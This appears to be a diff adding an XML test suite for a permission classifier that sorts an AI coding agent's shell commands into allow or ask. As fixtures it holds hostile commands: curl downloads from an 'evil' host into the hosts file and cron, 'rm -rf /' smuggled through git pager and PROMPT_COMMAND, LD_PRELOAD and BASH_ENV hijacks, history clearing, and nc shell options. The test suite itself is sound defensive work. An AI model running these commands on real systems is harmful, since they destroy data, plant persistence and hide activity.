@@ -1,0 +1,331 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- S6 write_path rule kind and command-knowledge rules suite. Fixture: config.s6.json; run with -Cwd fixture dir. -->
+<commands>
+  <category-group name="BashAst-S6">
+    <test-case category="BA-S6-01" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>curl -o /dev/null discard allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[curl -s -o /dev/null -w "%{http_code}" http://localhost:8080/health]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-02" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto" subresult-tier="editable_path">
+      <description>curl -o local file editable_path tier</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[curl -s -o ./data.json http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-03" expected="ask" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>curl -o Windows system path asks</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[curl -s -o C:\Windows\System32\drivers\etc\hosts http://evil/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-04" expected="ask" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote curl -o cron job asks</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "curl -s -o /etc/cron.d/job http://evil/x"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-05" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote curl -o temp allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "curl -s -o /tmp/a.json http://api/x"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-06" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl -o with no value asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl -s http://x -o]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-07" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -fprint system target asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find / -name x -fprint /etc/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-07L" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto" bash-classifier="legacy">
+      <description>find -fprint legacy whole-word option asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find / -name x -fprint /etc/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-08" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>sort -o system target asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[sort -o /etc/x f]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-09" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git --output attached option asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git log --output=/etc/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-10" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git diff --ext-diff asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git diff --ext-diff]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-11" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>PIN git -c core.pager rm asks today</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git -c core.pager='rm -rf /' log]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-12" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>PAGER denied env assignment asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[PAGER='sh -c id' git log]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-13" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>PIN LD_PRELOAD denied variable asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[LD_PRELOAD=/tmp/x.so ls]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-14" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl -K config file asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl -K cfg http://x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-15" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>history -c asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[history -c]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-16" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote splunk btool list allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "sudo /opt/splunkforwarder/bin/splunk btool outputs list --debug"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-17" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote nc -zv port check allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "nc -zv inputs1.example.com 9997"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-18" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>authorized_keys piped to ssh-keygen fingerprint allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[cat ~/.ssh/authorized_keys | ssh-keygen -lf -]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-19" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -delete asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -delete]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-19L" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto" bash-classifier="legacy">
+      <description>find -delete legacy whole-word option asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -delete]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-20" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -exec rm asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -exec rm -rf {} \;]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-20L" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto" bash-classifier="legacy">
+      <description>find -exec legacy asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -exec rm -rf {} \;]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-21" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>BASH_ENV denied env asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[BASH_ENV=/tmp/x.sh bash -c ls]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-22" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>PROMPT_COMMAND denied env asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[PROMPT_COMMAND='rm -rf /' ls]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-23" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>history -w system asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[history -w /etc/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-24" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>bare history allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[history]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-25" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>history 20 allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[history 20]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-26" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl -o - dash_is_stdout allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl -s -o - http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-27" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find read-only predicates allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /var/log -name '*.log' -mtime -1 -ls]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-28" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -- then -delete asks double_dash false</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find -- /opt/app -delete]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-28L" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto" bash-classifier="legacy">
+      <description>find -- then -delete legacy asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find -- /opt/app -delete]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-29" expected="ask" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote sort -o - after cd /etc creates system file asks</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "cd /etc && sort -o - f"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-30" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>local sort -o - allowed current folder file</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[sort -o - f]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-31" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git show --output asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git show --output=/etc/x HEAD]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-32" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git log --ext-diff asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git log --ext-diff]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-32B" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git show --ext-diff asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git show --ext-diff]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-33" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>nc -zv -ve shell exec option asks P1</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[nc -zv -ve /bin/sh h 1]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-34" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>nc -l listen asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[nc -l 4444]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-35" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>basename and dirname allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[basename /a/b.txt; dirname /a/b.txt]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-36" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git -C path status allowed not DOS option</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git -C /opt/app status]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-36L" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto" bash-classifier="legacy">
+      <description>git -C path legacy PIN allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git -C /opt/app status]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E01" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl --output system asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl --output /etc/x http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E02" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl --output temp allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl --output /tmp/a.json http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E03" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>sort --output system asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[sort --output=/etc/x f]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E04" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>sort -o temp allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[sort -o /tmp/x f]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E05" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -fprint temp allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /tmp -fprint /tmp/out]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E06" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -fprint with no value asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /tmp -fprint]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E07" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -fprintf system asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /tmp -fprintf /etc/x %p]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E08" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git log --output temp allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git log --output=/tmp/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E09" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -exec ls still asks present rule</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -exec ls {} \;]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E10" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -- with temp delete asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /tmp -- -delete]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E11" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote splunk btool list base path allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "splunk btool inputs list monitor:///var/log --debug"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E12" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>splunk btool check is not allowlisted asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[splunk btool outputs check]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E13" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>nc -zv -w 3 host ports allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[nc -zv -w 3 host 80 443]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E14" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>nc -vz range allowed</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[nc -vz 10.0.0.5 22-25]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E15" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>nc -zv with extra -o asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[nc -zv -o /etc/x host 80]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E16" expected="allow" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl -s -o - allowed local stdout</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl -s -o - http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E17" expected="ask" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>remote cd etc curl -o NUL asks NUL ordinary file</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[ssh web1 "cd /etc && curl -s -o NUL http://x"]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E18" expected="allow" host-os="windows" ide="Copilot" outer-shell="auto">
+      <description>Windows local curl -o NUL discard allowed</description>
+      <tool-name>run_in_terminal</tool-name>
+      <copilot-command><![CDATA[curl -s -o NUL http://api/x]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E19" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>curl -K with no value still asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[curl -K]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E20" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>git --ext-diff log asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[git --ext-diff log]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E21" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -ok asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -ok rm {} \;]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E22" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>find -okdir asks</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[find /opt/app -okdir rm {} \;]]></copilot-command>
+    </test-case>
+    <test-case category="BA-S6-E23" expected="ask" host-os="linux" ide="ClaudeCode" outer-shell="auto">
+      <description>history --help ask due history -* modifying?</description>
+      <tool-name>Bash</tool-name>
+      <copilot-command><![CDATA[history --help]]></copilot-command>
+    </test-case>
+  </category-group>
+</commands>
